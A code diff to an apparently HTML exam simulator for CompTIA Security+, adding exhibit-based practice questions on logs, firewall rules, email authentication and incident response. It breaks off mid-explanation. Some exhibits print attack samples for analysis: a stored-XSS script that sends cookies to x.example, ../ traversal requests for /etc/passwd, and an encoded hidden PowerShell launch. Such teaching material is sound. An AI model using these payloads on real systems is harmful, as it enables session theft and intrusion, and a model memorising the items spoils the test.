@@ -1347,6 +1347,7 @@ button .ico{pointer-events:none;}
 .pbq-evidence-b{max-height:420px;overflow:auto;padding:10px 14px;font-family:var(--font-mono);font-size:11.5px;line-height:1.65;}
 .term-cmd{color:var(--code-cyan,var(--accent));}
 .term-cmd::before{content:"$ ";color:var(--text-dim);}
+.ev-text{margin:0;white-space:pre-wrap;word-break:break-word;font-family:var(--font-mono);font-size:12.5px;line-height:1.55;color:var(--text);}
 .term-out{white-space:pre-wrap;color:var(--text-muted);margin:2px 0 10px;}
 .term-ts{color:var(--text-dim);margin-right:8px;}
 .ev-table{width:100%;border-collapse:collapse;font-size:11px;}
@@ -1832,105 +1833,6 @@ html[data-theme="light"] #exam-screen[data-layout="compact"] .xcard .opt-row{bor
   <symbol id="i-alert" viewBox="0 0 24 24"><path d="M10.3 3.9 1.9 18a2 2 0 0 0 1.7 3h16.8a2 2 0 0 0 1.7-3L13.7 3.9a2 2 0 0 0-3.4 0z"/><path d="M12 9v4M12 17h.01"/></symbol>
 </svg>
 
-<!-- ==================== WELCOME SCREEN ==================== -->
-<div id="welcome-screen" class="screen active">
-  <div class="welcome-wrap">
-    <div class="welcome-brand">
-      <div class="brand-icon"><svg class="ico"><use href="#i-shield"/></svg></div>
-      <div>
-        <div class="brand-name">SY0-701 Exam Simulator</div>
-        <div class="brand-sub">CompTIA Security+ · 450 MCQs · 70 interactive PBQs · 15 domain exams · SY0-801 preview</div>
-      </div>
-    </div>
-
-    <div class="ai-status">
-      <div class="ai-dot"></div>
-          Five full-length forms · 90 questions · 90 minutes · PBQs first
-    </div>
-
-    <div class="setup-card">
-      <h2>Choose a session type</h2>
-      <div class="mode-grid" id="mode-grid">
-        <div class="mode-card selected" data-mode="exam">
-          <div class="mode-card-icon"><svg class="ico"><use href="#i-exam"/></svg></div>
-          <div class="mode-card-title">Exam Mode</div>
-          <div class="mode-card-desc">90 questions · 90 min · No hints · Mirrors real exam conditions</div>
-        </div>
-        <div class="mode-card" data-mode="study">
-          <div class="mode-card-icon"><svg class="ico"><use href="#i-study"/></svg></div>
-          <div class="mode-card-title">Study Mode</div>
-          <div class="mode-card-desc">10–90 questions · Instant feedback · Hints available · Domain filter</div>
-        </div>
-      </div>
-    </div>
-
-    <div class="setup-card" id="study-options-card" style="display:none">
-      <h2>Study Options</h2>
-      <div style="margin-bottom:16px">
-        <label class="field-label">Question Count</label>
-        <div style="display:flex;gap:8px;flex-wrap:wrap">
-          <label style="display:flex;align-items:center;gap:6px;font-size:13px;cursor:pointer">
-            <input type="radio" name="study-count" value="10" style="accent-color:var(--accent)"> 10
-          </label>
-          <label style="display:flex;align-items:center;gap:6px;font-size:13px;cursor:pointer">
-            <input type="radio" name="study-count" value="20" checked style="accent-color:var(--accent)"> 20
-          </label>
-          <label style="display:flex;align-items:center;gap:6px;font-size:13px;cursor:pointer">
-            <input type="radio" name="study-count" value="30" style="accent-color:var(--accent)"> 30
-          </label>
-                  <label style="display:flex;align-items:center;gap:6px;font-size:13px"><input type="radio" name="study-count" value="60" style="accent-color:var(--accent)"> 60</label>
-                          <label style="display:flex;align-items:center;gap:6px;font-size:13px"><input type="radio" name="study-count" value="90" style="accent-color:var(--accent)"> 90</label>
-        </div>
-      </div>
-      <div style="margin-bottom:16px">
-        <label class="field-label">Domain Focus</label>
-        <div class="domain-chips" id="domain-chips">
-          <div class="domain-chip selected" data-domain="all">All Domains</div>
-          <div class="domain-chip" data-domain="1.0">1.0 — General Security</div>
-          <div class="domain-chip" data-domain="2.0">2.0 — Threats &amp; Vulns</div>
-          <div class="domain-chip" data-domain="3.0">3.0 — Architecture</div>
-          <div class="domain-chip" data-domain="4.0">4.0 — Operations</div>
-          <div class="domain-chip" data-domain="5.0">5.0 — Program Mgmt</div>
-        </div>
-      </div>
-      <div>
-        <label class="field-label">Question Types</label>
-        <div style="display:flex;gap:10px;flex-wrap:wrap">
-          <label style="display:flex;align-items:center;gap:6px;font-size:13px;cursor:pointer">
-            <input type="checkbox" id="type-mcq" checked style="accent-color:var(--accent)"> MCQ
-          </label>
-          <label style="display:flex;align-items:center;gap:6px;font-size:13px;cursor:pointer">
-            <input type="checkbox" id="type-pbq" checked style="accent-color:var(--accent)"> PBQ (Interactive)
-          </label>
-        </div>
-      </div>
-    </div>
-
-    <div class="setup-card" style="display:none">
-      <h2>Study Materials <span class="tag">Unavailable</span></h2>
-      <div class="source-upload" id="pdf-upload-zone">
-        <div class="source-upload-icon"><svg class="ico"><use href="#i-file"/></svg></div>
-        <div class="source-upload-text">Drop Messer / Seidl PDF files here or click to browse</div>
-        <div class="source-upload-hint">Questions will be grounded in your uploaded materials</div>
-        <input type="file" id="pdf-input" accept=".pdf" multiple style="display:none">
-      </div>
-      <div class="upload-progress" id="upload-progress">
-        <div class="upload-progress-bar-bg"><div class="upload-progress-bar" id="upload-bar" style="width:0%"></div></div>
-        <div class="upload-status" id="upload-status"></div>
-      </div>
-    </div>
-
-    <div style="display:flex;gap:10px;align-items:center;margin-bottom:6px">
-      <input id="candidate-name" type="text" placeholder="Your name (optional)"
-        style="flex:1;background:var(--surface);border:1px solid var(--border);color:var(--text);padding:10px 14px;border-radius:var(--radius);font-size:14px">
-    </div>
-    <button class="btn-start" id="btn-begin">
-      <span id="begin-btn-text">Begin Exam</span> →
-    </button>
-  </div>
-      <div id="past-results-section" style="display:none" class="setup-card"><div id="past-results-list"></div></div>
-</div>
-
 <!-- ==================== EXAM SCREEN ==================== -->
 <div id="exam-screen" class="screen" data-ephase="item">
   <!-- TOP BAR -->
@@ -2139,25 +2041,6 @@ html[data-theme="light"] #exam-screen[data-layout="compact"] .xcard .opt-row{bor
   </div>
 </div>
 
-<!-- ==================== REVIEW SCREEN ==================== -->
-<div id="review-screen" class="screen">
-  <div class="review-wrap">
-    <div class="review-topbar">
-      <h2>Answer Review</h2>
-      <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap">
-        <div class="review-filters">
-          <button class="filter-chip active" data-filter="all" onclick="applyReviewFilter(this,'all')">All</button>
-          <button class="filter-chip" data-filter="incorrect" onclick="applyReviewFilter(this,'incorrect')">Incorrect</button>
-          <button class="filter-chip" data-filter="flagged" onclick="applyReviewFilter(this,'flagged')">Flagged</button>
-          <button class="filter-chip" data-filter="correct" onclick="applyReviewFilter(this,'correct')">Correct</button>
-        </div>
-        <button class="btn-result ghost" style="padding:6px 14px;font-size:12px" onclick="showScreen('results-screen')">← Results</button>
-      </div>
-    </div>
-    <div id="review-list"></div>
-  </div>
-</div>
-
 <!-- ==================== MODALS ==================== -->
 <!-- End Exam Confirm -->
 <div class="modal-overlay" id="modal-end">
@@ -2208,16 +2091,6 @@ html[data-theme="light"] #exam-screen[data-layout="compact"] .xcard .opt-row{bor
     <div class="modal-btns">
       <button class="modal-btn-cancel" onclick="closeModal('modal-time-warn')">Continue</button>
     </div>
-  </div>
-</div>
-
-<!-- AI Generation Loading -->
-<div class="modal-overlay" id="modal-generating">
-  <div class="modal-box" style="text-align:center;max-width:380px">
-    <div class="ai-spinner"></div>
-    <div class="modal-title">Generating Questions</div>
-    <div class="modal-body" id="modal-gen-status">Initializing AI engine...</div>
-    <div class="ai-loading-bar-bg"><div class="ai-loading-bar"></div></div>
   </div>
 </div>
 
@@ -4998,7 +4871,8 @@ function rightSizePBQ(q,max){
 PBQ_SEEDS.forEach(q=>{ rightSizePBQ(q); if(PBQ_OUT_OF_SCOPE[q.id]) q.outOfScope=PBQ_OUT_OF_SCOPE[q.id]; });
 // Pool used to assemble exams (full forms and domain exams); the Lab still shows everything.
 const PBQ_EXAM_POOL=PBQ_SEEDS.filter(q=>!q.outOfScope);
-const SEED_QUESTIONS = [...SEED_V1, ...BULK_MCQS, ...DOMAIN_EXPANSION_MCQ];
+const EXHIBIT_MCQ=[{"id":"ex001","type":"mcq-single","domain":"4.0","obj":"4.9","evidence":{"type":"log","title":"auth.log - bastion01","lines":[{"ts":"02:11:04","level":"warn","msg":"sshd: Failed password for invalid user admin from 203.0.113.50 port 51122"},{"ts":"02:11:06","level":"warn","msg":"sshd: Failed password for invalid user test from 203.0.113.50 port 51130"},{"ts":"02:11:09","level":"warn","msg":"sshd: Failed password for invalid user oracle from 203.0.113.50 port 51141"},{"ts":"02:11:12","level":"warn","msg":"sshd: Failed password for backup from 203.0.113.50 port 51150"},{"ts":"02:11:15","level":"info","msg":"sshd: Accepted password for backup from 203.0.113.50 port 51158"},{"ts":"02:11:16","level":"info","msg":"sshd: pam_unix(sshd:session): session opened for user backup"}]},"stem":"An analyst reviews the exhibit after an overnight alert. What should the analyst conclude?","options":[{"id":"A","text":"A remote host guessed credentials and logged in as the backup account","correct":true},{"id":"B","text":"An administrator mistyped the backup password several times","correct":false},{"id":"C","text":"The SSH service restarted and replayed old sessions","correct":false},{"id":"D","text":"A port scan probed the server but never authenticated","correct":false}],"explanation":"Repeated failures for several usernames from one external address followed by a successful password login is a successful credential-guessing attack. The backup account should be disabled and investigated. A port scan would not show authentication attempts, and an administrator would not try invalid usernames.","reference":"Objective 4.9 - Data sources: log data"},{"id":"ex002","type":"mcq-single","domain":"4.0","obj":"4.4","evidence":{"type":"table","title":"SIEM rule statistics - last 7 days","columns":["Rule","Alerts","Source host","Analyst outcome"],"rows":[["Port sweep detected","8,412","10.9.0.15 (authorised scanner)","False positive 99%"],["Port sweep detected","14","10.4.2.77 (workstation)","True positive 2"],["Impossible travel","37","Various","True positive 11"]]},"stem":"Analysts are ignoring the port sweep rule because of alert volume. What is the BEST next step?","options":[{"id":"A","text":"Disable the port sweep rule until the volume drops","correct":false},{"id":"B","text":"Tune the rule to exclude the authorised scanner while keeping it for other hosts","correct":true},{"id":"C","text":"Raise the SIEM retention period so alerts can be reviewed later","correct":false},{"id":"D","text":"Forward all port sweep alerts to the help desk queue","correct":false}],"explanation":"Alert tuning removes known-good activity (the authorised scanner) so the rule keeps detecting real sweeps such as the workstation. Disabling the rule loses the two true positives; retention and forwarding do not fix alert fatigue.","reference":"Objective 4.4 - Alerting and monitoring: alert tuning"},{"id":"ex003","type":"mcq-single","domain":"4.0","obj":"4.5","evidence":{"type":"text","title":"edge-fw01 access list (evaluated top to bottom)","lines":["10 permit tcp any host 203.0.113.20 eq 443","20 deny   tcp host 198.51.100.66 host 203.0.113.20 eq 443","30 permit tcp 10.20.0.0/16 host 203.0.113.20 eq 22","40 deny   ip any any"]},"stem":"Traffic from 198.51.100.66 is still reaching the web server on 443. Why?","options":[{"id":"A","text":"Rule 40 overrides every rule above it","correct":false},{"id":"B","text":"Rule 20 uses the wrong protocol for HTTPS","correct":false},{"id":"C","text":"Rule 10 matches first, so rule 20 is never evaluated","correct":true},{"id":"D","text":"Rule 30 permits the address through the management range","correct":false}],"explanation":"Firewalls process rules top-down and stop at the first match. The broad permit in rule 10 matches the attacker before the specific deny in rule 20. Move the deny above the permit. Rule 40 only catches what nothing above matched.","reference":"Objective 4.5 - Firewall rules and access lists"},{"id":"ex004","type":"mcq-single","domain":"4.0","obj":"4.5","evidence":{"type":"text","title":"Message headers (excerpt)","lines":["From: \"Payroll\" <payroll@corp-example.com>","Received: from mail.badhost.example (198.51.100.23)","Received-SPF: fail (corp-example.com does not designate 198.51.100.23 as permitted sender)","Authentication-Results: dkim=none; dmarc=fail (p=none) header.from=corp-example.com","X-Delivered-To: inbox"]},"stem":"The spoofed message failed SPF but still reached the inbox. Which change would MOST directly stop similar messages?","options":[{"id":"A","text":"Publish a DMARC policy of quarantine or reject for corp-example.com","correct":true},{"id":"B","text":"Add the sending IP address to the SPF record","correct":false},{"id":"C","text":"Disable DKIM signing for outbound mail","correct":false},{"id":"D","text":"Lower the TTL on the domain MX record","correct":false}],"explanation":"DMARC with p=none only reports failures; receivers still deliver the message. A quarantine or reject policy tells receivers to act on SPF/DKIM failures. Adding the attacker to SPF would authorise the spoofing, and DKIM signing or MX TTL changes do not affect this message.","reference":"Objective 4.5 - Email security: SPF, DKIM, DMARC"},{"id":"ex005","type":"mcq-single","domain":"4.0","obj":"4.6","evidence":{"type":"table","title":"Quarterly access review - j.morgan","columns":["Role","Granted","Reason on record","Still required?"],"rows":[["Finance-Analyst","2026-03","Transfer to Finance","Yes"],["HR-Records-Read","2024-06","Previous HR role","No"],["Payroll-Approver","2024-09","Cover for HR lead","No"]]},"stem":"What does the review exhibit reveal?","options":[{"id":"A","text":"A shared account used by two departments","correct":false},{"id":"B","text":"Permissions from earlier roles were never removed","correct":true},{"id":"C","text":"An account that should be disabled for inactivity","correct":false},{"id":"D","text":"Separation of duties enforced correctly","correct":false}],"explanation":"Access from previous roles accumulated after the transfer (privilege creep). The fix is to remove HR-Records-Read and Payroll-Approver and to tie role changes to deprovisioning. Holding finance and payroll approval rights together also weakens separation of duties.","reference":"Objective 4.6 - Identity and access management: permission assignments"},{"id":"ex006","type":"mcq-single","domain":"4.0","obj":"4.3","evidence":{"type":"table","title":"Vulnerability scan summary","columns":["ID","CVSS","Asset","Exposure","Exploit status"],"rows":[["V-1","9.8","HR file server","Internal only","No known exploit"],["V-2","8.1","Remote access gateway","Internet-facing","Exploited in the wild"],["V-3","7.5","Print server","Internal only","Proof of concept"],["V-4","5.3","Intranet wiki","Internal only","No known exploit"]]},"stem":"The team can patch one item tonight. Which should it be?","options":[{"id":"A","text":"V-1, because it has the highest CVSS score","correct":false},{"id":"B","text":"V-3, because a proof of concept is public","correct":false},{"id":"C","text":"V-4, because it is the easiest to patch","correct":false},{"id":"D","text":"V-2, because it is internet-facing and actively exploited","correct":true}],"explanation":"Prioritisation weighs exposure and exploitation, not CVSS alone. An internet-facing gateway with active exploitation is the most likely to be attacked tonight. V-1 scores higher but is internal with no known exploit.","reference":"Objective 4.3 - Vulnerability analysis: prioritisation"},{"id":"ex007","type":"mcq-single","domain":"4.0","obj":"4.8","evidence":{"type":"log","title":"Incident ticket INC-2291 - activity log","lines":[{"ts":"10:02","level":"crit","msg":"EDR: ransomware behaviour detected on FS-03"},{"ts":"10:09","level":"info","msg":"Analyst: restored FS-03 from last night's backup"},{"ts":"10:41","level":"crit","msg":"EDR: ransomware behaviour detected on FS-03 again"},{"ts":"10:44","level":"info","msg":"Analyst: removed FS-03 from the network"},{"ts":"11:30","level":"info","msg":"Analyst: reimaged FS-03 and restored from backup"}]},"stem":"Why did the infection return at 10:41?","options":[{"id":"A","text":"The backup was taken after the infection began","correct":false},{"id":"B","text":"Recovery was attempted before the host was contained","correct":true},{"id":"C","text":"The EDR agent generated a false positive","correct":false},{"id":"D","text":"Lessons learned were skipped before recovery","correct":false}],"explanation":"The analyst restored the server while it was still connected and the attacker's foothold remained, so the ransomware ran again. Containment (isolating the host) must come before eradication and recovery.","reference":"Objective 4.8 - Incident response process"},{"id":"ex008","type":"mcq-single","domain":"4.0","obj":"4.9","evidence":{"type":"table","title":"NetFlow summary - 01:00 to 04:00","columns":["Source","Destination","Port","Bytes","30-day average"],"rows":[["10.2.3.4 (finance-db)","203.0.113.140","443","18.2 GB","52 MB"],["10.2.3.9 (web-01)","10.2.3.4","5432","410 MB","390 MB"],["10.2.3.4 (finance-db)","10.0.0.53","53","2 MB","2 MB"]]},"stem":"Which conclusion BEST fits the NetFlow data?","options":[{"id":"A","text":"The web tier is overloading the database","correct":false},{"id":"B","text":"Normal database replication to a cloud replica","correct":false},{"id":"C","text":"Possible data exfiltration from the database server","correct":true},{"id":"D","text":"A DNS misconfiguration on the database server","correct":false}],"explanation":"The database suddenly sent 18 GB to an unfamiliar external address outside business hours, far above its baseline. Replication would use a known destination and normally be documented. The web-to-database and DNS flows are in line with their averages.","reference":"Objective 4.9 - Data sources: network data"},{"id":"ex009","type":"mcq-single","domain":"4.0","obj":"4.1","evidence":{"type":"text","title":"core-sw01 running configuration (excerpt)","lines":["snmp-server community public RO","snmp-server community private RW","snmp-server host 10.9.0.20 version 2c public","ip ssh version 2"]},"stem":"Which change MOST improves the security of this switch's management?","options":[{"id":"A","text":"Replace the default community strings with SNMPv3 users using authentication and encryption","correct":true},{"id":"B","text":"Change SSH to version 1 for compatibility with older tools","correct":false},{"id":"C","text":"Add a second SNMP trap host for redundancy","correct":false},{"id":"D","text":"Rename the read-write community to \"admin\"","correct":false}],"explanation":"public/private are well-known defaults, and the read-write string lets anyone who guesses it change the configuration. SNMPv3 adds authentication and encryption. Renaming one string is weaker, SSH v1 is insecure, and another trap host adds nothing.","reference":"Objective 4.1 - Hardening network devices"},{"id":"ex010","type":"mcq-single","domain":"4.0","obj":"4.1","evidence":{"type":"text","title":"/etc/ssh/sshd_config (excerpt)","lines":["Port 22","PermitRootLogin yes","PasswordAuthentication yes","MaxAuthTries 6"]},"stem":"This internet-facing server is being brute forced. Which change MOST reduces the risk?","options":[{"id":"A","text":"Move SSH from port 22 to port 2222","correct":false},{"id":"B","text":"Increase MaxAuthTries to 10 to reduce lockouts","correct":false},{"id":"C","text":"Disable root login and require key-based authentication","correct":true},{"id":"D","text":"Enable verbose logging for all SSH sessions","correct":false}],"explanation":"Removing password authentication and direct root login defeats password guessing entirely. A different port only reduces noise, more tries helps the attacker, and verbose logging detects rather than prevents.","reference":"Objective 4.1 - Hardening servers"},{"id":"ex011","type":"mcq-single","domain":"4.0","obj":"4.6","evidence":{"type":"table","title":"Domain password policy","columns":["Setting","Value"],"rows":[["Minimum length","12"],["Complexity","Enabled"],["Maximum age","90 days"],["Password history","24"],["Account lockout threshold","0 (never lock)"]]},"stem":"An attacker is guessing passwords against the VPN portal. Which setting MOST directly allows this?","options":[{"id":"A","text":"Maximum age of 90 days","correct":false},{"id":"B","text":"Account lockout threshold of 0","correct":true},{"id":"C","text":"Password history of 24","correct":false},{"id":"D","text":"Minimum length of 12","correct":false}],"explanation":"With no lockout threshold an attacker can make unlimited online guesses. Length, complexity and history strengthen passwords; maximum age limits how long a stolen password works. None stop unlimited attempts.","reference":"Objective 4.6 - Password concepts and account lockout"},{"id":"ex012","type":"mcq-single","domain":"4.0","obj":"4.7","evidence":{"type":"text","title":"SOAR playbook: phishing-report (v3)","lines":["1. Trigger: user clicks the \"Report phish\" button","2. Extract sender, subject and URLs from the message","3. Search all mailboxes for messages with the same subject","4. Delete every match from all mailboxes","5. Notify the SOC channel with a summary"]},"stem":"Which change BEST reduces the risk of this playbook harming the business?","options":[{"id":"A","text":"Run the playbook only once per day","correct":false},{"id":"B","text":"Remove the notification step to reduce noise","correct":false},{"id":"C","text":"Add an analyst approval or quarantine step before the deletion","correct":true},{"id":"D","text":"Search by sender only instead of subject","correct":false}],"explanation":"Deleting every message that shares a subject could remove legitimate mail with no human check. A guard rail (approval or quarantine instead of delete) keeps the speed of automation while limiting damage from a false positive.","reference":"Objective 4.7 - Automation and orchestration: guard rails"},{"id":"ex013","type":"mcq-single","domain":"4.0","obj":"4.8","evidence":{"type":"table","title":"Chain of custody - laptop LT-0447","columns":["Date/time","Released by","Received by","Purpose"],"rows":[["03-Mar 09:10","R. Shah (responder)","M. Lee (evidence locker)","Storage"],["03-Mar 14:00","M. Lee (evidence locker)","-","Imaging"],["03-Mar 16:30","-","M. Lee (evidence locker)","Returned"]]},"stem":"Opposing counsel will challenge this evidence. What is the weakness?","options":[{"id":"A","text":"Imaging should have been done before storage","correct":false},{"id":"B","text":"The laptop should have been powered on for imaging","correct":false},{"id":"C","text":"The responder should not have signed the form","correct":false},{"id":"D","text":"No one recorded who held the laptop between 14:00 and 16:30","correct":true}],"explanation":"Chain of custody must show who held the evidence at every moment. The 14:00 to 16:30 entries name no recipient or releaser, leaving a gap that weakens admissibility.","reference":"Objective 4.8 - Digital forensics: chain of custody"},{"id":"ex014","type":"mcq-single","domain":"4.0","obj":"4.2","evidence":{"type":"table","title":"Asset inventory extract","columns":["Asset","Owner","Last seen","OS support"],"rows":[["SRV-OLD-07","(none)","412 days ago","End of life 2022"],["SRV-WEB-02","Web team","Today","Supported"],["LT-0991","A. Ito","Yesterday","Supported"]]},"stem":"What is the correct handling for SRV-OLD-07?","options":[{"id":"A","text":"Assign an owner, confirm it is unused, then decommission and sanitize it","correct":true},{"id":"B","text":"Leave it in place because it is not being used","correct":false},{"id":"C","text":"Patch it with the last available updates and keep it running","correct":false},{"id":"D","text":"Delete the inventory record so reports stay clean","correct":false}],"explanation":"An unowned, unsupported, long-unused asset is risk with no benefit. Asset management assigns ownership, then decommissions it with sanitization and an updated record. Deleting the record hides the risk.","reference":"Objective 4.2 - Asset management: disposal"},{"id":"ex015","type":"mcq-single","domain":"2.0","obj":"2.4","evidence":{"type":"log","title":"Web server access log","lines":[{"ts":"14:20:11","level":"info","msg":"198.51.100.17 \"GET /download?file=report.pdf HTTP/1.1\" 200 88210"},{"ts":"14:20:19","level":"info","msg":"198.51.100.17 \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 2314"},{"ts":"14:20:27","level":"info","msg":"198.51.100.17 \"GET /download?file=../../../../etc/shadow HTTP/1.1\" 403 0"}]},"stem":"Which attack does the exhibit show?","options":[{"id":"A","text":"Directory traversal","correct":true},{"id":"B","text":"SQL injection","correct":false},{"id":"C","text":"Cross-site request forgery","correct":false},{"id":"D","text":"Buffer overflow","correct":false}],"explanation":"The ../ sequences step out of the download folder to read system files, and /etc/passwd was returned (200). Validate and canonicalise file paths and restrict the application to its folder.","reference":"Objective 2.4 - Application attacks"},{"id":"ex016","type":"mcq-single","domain":"2.0","obj":"2.4","evidence":{"type":"log","title":"Web application log","lines":[{"ts":"09:01:44","level":"info","msg":"POST /comments user=guest42 body=\"<script>fetch('//x.example/c?'+document.cookie)<\/script>\" 201"},{"ts":"09:02:10","level":"info","msg":"GET /comments user=m.ortiz 200"},{"ts":"09:02:31","level":"info","msg":"GET /comments user=admin 200"},{"ts":"09:03:05","level":"warn","msg":"x.example received cookie value for session=admin..."}]},"stem":"Which vulnerability is being exploited?","options":[{"id":"A","text":"Reflected cross-site scripting","correct":false},{"id":"B","text":"Cross-site request forgery","correct":false},{"id":"C","text":"Stored cross-site scripting","correct":true},{"id":"D","text":"Session fixation","correct":false}],"explanation":"The script was saved with the comment and runs for every later viewer, including the administrator, sending their cookies out. That is stored XSS. Reflected XSS only fires for someone who clicks a crafted link. Output encoding and HttpOnly cookies are the fixes.","reference":"Objective 2.4 - Application attacks"},{"id":"ex017","type":"mcq-single","domain":"2.0","obj":"2.4","evidence":{"type":"log","title":"Identity provider sign-in log","lines":[{"ts":"03:00:02","level":"warn","msg":"logon failure user=a.adams src=198.51.100.90 reason=bad password"},{"ts":"03:00:09","level":"warn","msg":"logon failure user=b.bauer src=198.51.100.90 reason=bad password"},{"ts":"03:00:15","level":"warn","msg":"logon failure user=c.chen src=198.51.100.90 reason=bad password"},{"ts":"03:00:22","level":"info","msg":"... 311 more accounts, one attempt each, same source ..."},{"ts":"03:41:50","level":"info","msg":"logon success user=r.patel src=198.51.100.90"}]},"stem":"Which attack BEST matches the pattern?","options":[{"id":"A","text":"Brute force against one account","correct":false},{"id":"B","text":"Password spraying","correct":true},{"id":"C","text":"Credential stuffing with breached pairs","correct":false},{"id":"D","text":"Pass-the-hash","correct":false}],"explanation":"One attempt per account across hundreds of accounts from one source keeps under lockout thresholds, which is password spraying. Brute force targets one account repeatedly; credential stuffing replays known username/password pairs.","reference":"Objective 2.4 - Indicators: password attacks"},{"id":"ex018","type":"mcq-single","domain":"2.0","obj":"2.2","evidence":{"type":"text","title":"Email received by staff","lines":["From: \"IT Service Desk\" <servicedesk@corp-examp1e.com>","Subject: Mandatory password reset by 17:00 today","Body: Your account will be locked. Reset now: https://corp-examp1e.com/sso/reset"]},"stem":"Which technique is the attacker relying on?","options":[{"id":"A","text":"A look-alike domain impersonating the company with urgency","correct":true},{"id":"B","text":"A watering hole on a site the staff already visit","correct":false},{"id":"C","text":"Vishing by a caller posing as IT","correct":false},{"id":"D","text":"A supply chain compromise of the mail provider","correct":false}],"explanation":"The domain swaps the letter l for the digit 1 (typosquatting / brand impersonation) and adds a deadline to rush the reader. Check sender domains and report rather than click.","reference":"Objective 2.2 - Human vectors: phishing"},{"id":"ex019","type":"mcq-single","domain":"2.0","obj":"2.4","evidence":{"type":"text","title":"EDR process tree - WS-FIN-12","lines":["outlook.exe"," └─ winword.exe  \"Invoice_4471.docm\"","     └─ cmd.exe /c powershell -nop -w hidden -enc JABjAD0A...","         └─ powershell.exe -> connects 198.51.100.44:443"]},"stem":"What was the MOST likely initial vector?","options":[{"id":"A","text":"A malicious macro in an emailed document","correct":true},{"id":"B","text":"A drive-by download from a compromised website","correct":false},{"id":"C","text":"An exploited remote desktop service","correct":false},{"id":"D","text":"A malicious USB device","correct":false}],"explanation":"Outlook opened a macro-enabled Word document, which spawned a hidden, encoded PowerShell command that called out. Blocking macros from the internet and attachment sandboxing address this vector.","reference":"Objective 2.4 - Indicators: malicious code"},{"id":"ex020","type":"mcq-single","domain":"2.0","obj":"2.4","evidence":{"type":"text","title":"arp -a on a user workstation","lines":["Interface: 192.168.10.57","  192.168.10.1     a4-5e-60-11-22-33     dynamic","  192.168.10.23    a4-5e-60-11-22-33     dynamic","  192.168.10.40    3c-22-fb-9a-01-7e     dynamic"]},"stem":"What does the ARP table suggest?","options":[{"id":"A","text":"A DHCP starvation attack","correct":false},{"id":"B","text":"A duplicate DNS record","correct":false},{"id":"C","text":"MAC flooding of the switch","correct":false},{"id":"D","text":"ARP poisoning for an on-path attack","correct":true}],"explanation":"The default gateway (.1) and another host (.23) resolve to the same MAC address, which indicates the host at .23 is impersonating the gateway to intercept traffic. Dynamic ARP inspection mitigates it.","reference":"Objective 2.4 - Network attacks"},{"id":"ex021","type":"mcq-single","domain":"3.0","obj":"3.4","evidence":{"type":"table","title":"Backup schedule","columns":["Day","Time","Type"],"rows":[["Sunday","23:00","Full"],["Monday","23:00","Differential"],["Tuesday","23:00","Differential"],["Wednesday","23:00","Differential"],["Thursday","23:00","Differential"]]},"stem":"The server fails on Thursday at 15:00. Which backups are needed to restore it?","options":[{"id":"A","text":"Sunday full only","correct":false},{"id":"B","text":"Sunday full plus Wednesday differential","correct":true},{"id":"C","text":"Sunday full plus Monday, Tuesday and Wednesday differentials","correct":false},{"id":"D","text":"Wednesday differential only","correct":false}],"explanation":"A differential holds every change since the last full backup, so only the most recent differential (Wednesday) is needed with the full. Incremental backups would need every backup in the chain.","reference":"Objective 3.4 - Backups"},{"id":"ex022","type":"mcq-single","domain":"3.0","obj":"3.2","evidence":{"type":"table","title":"Network zones and inbound rules","columns":["Host","Zone","Inbound from internet"],"rows":[["web-01","Screened subnet","443/TCP"],["mail-relay","Screened subnet","25/TCP"],["db-01 (customer data)","Screened subnet","3306/TCP"],["hr-app","Internal","None"]]},"stem":"Which design flaw should be fixed FIRST?","options":[{"id":"A","text":"The mail relay accepts SMTP from the internet","correct":false},{"id":"B","text":"The HR application has no internet access","correct":false},{"id":"C","text":"The customer database sits in the screened subnet and accepts connections from the internet","correct":true},{"id":"D","text":"The web server accepts HTTPS from the internet","correct":false}],"explanation":"A database holding customer data should be internal and reachable only from the application tier, never directly from the internet. Public web and mail services are expected in the screened subnet.","reference":"Objective 3.2 - Secure infrastructure: zones and placement"},{"id":"ex023","type":"mcq-single","domain":"3.0","obj":"3.3","evidence":{"type":"table","title":"Data catalogue entry","columns":["Dataset","Label","Contents","Location"],"rows":[["customer_export_2026","Public","Names, emails, national ID numbers","Shared marketing drive"]]},"stem":"What should be done with this dataset?","options":[{"id":"A","text":"Keep the label because marketing owns the drive","correct":false},{"id":"B","text":"Encrypt the drive but keep the Public label","correct":false},{"id":"C","text":"Delete the national ID column and keep the rest public","correct":false},{"id":"D","text":"Reclassify it as confidential or restricted and move it to a controlled location","correct":true}],"explanation":"National ID numbers are sensitive regulated data; the Public label is wrong and drives the wrong handling. Reclassify, restrict access and store it where controls match the classification.","reference":"Objective 3.3 - Data classification"},{"id":"ex024","type":"mcq-single","domain":"3.0","obj":"3.1","evidence":{"type":"text","title":"storage.tf (infrastructure as code)","lines":["resource \"storage_bucket\" \"invoices\" {","  name = \"acme-invoices\"","  acl  = \"public-read\"","  versioning = true","}"]},"stem":"Invoices in this bucket are appearing in search engines. What is the BEST fix?","options":[{"id":"A","text":"Turn off versioning on the bucket","correct":false},{"id":"B","text":"Change the ACL to private in the template and redeploy","correct":true},{"id":"C","text":"Rename the bucket so the URL changes","correct":false},{"id":"D","text":"Fix the ACL by hand in the cloud console only","correct":false}],"explanation":"The template sets public-read, so every deployment recreates the exposure. Fixing it in the code keeps the configuration consistent; a console-only fix drifts back on the next deployment.","reference":"Objective 3.1 - Architecture models: infrastructure as code"},{"id":"ex025","type":"mcq-single","domain":"3.0","obj":"3.4","evidence":{"type":"table","title":"Business impact analysis summary","columns":["System","RTO","RPO"],"rows":[["Online payments","15 minutes","0 minutes"],["Intranet","3 days","24 hours"],["HR portal","24 hours","24 hours"],["Archive search","1 week","1 week"]]},"stem":"Which system justifies a hot site with continuous replication?","options":[{"id":"A","text":"Online payments","correct":true},{"id":"B","text":"Intranet","correct":false},{"id":"C","text":"HR portal","correct":false},{"id":"D","text":"Archive search","correct":false}],"explanation":"A 15-minute RTO and zero data loss need fully equipped, replicated infrastructure (a hot site). The others tolerate hours or days, which warm or cold sites can meet at lower cost.","reference":"Objective 3.4 - Resilience: site considerations"},{"id":"ex026","type":"mcq-single","domain":"5.0","obj":"5.2","evidence":{"type":"table","title":"Risk register entry","columns":["Asset","Asset value","Exposure factor","ARO"],"rows":[["Regional warehouse systems","$400,000","50%","0.1 (once in 10 years)"]]},"stem":"What is the annualised loss expectancy for this risk?","options":[{"id":"A","text":"$200,000","correct":false},{"id":"B","text":"$40,000","correct":false},{"id":"C","text":"$20,000","correct":true},{"id":"D","text":"$2,000","correct":false}],"explanation":"SLE = asset value x EF = $400,000 x 0.5 = $200,000. ALE = SLE x 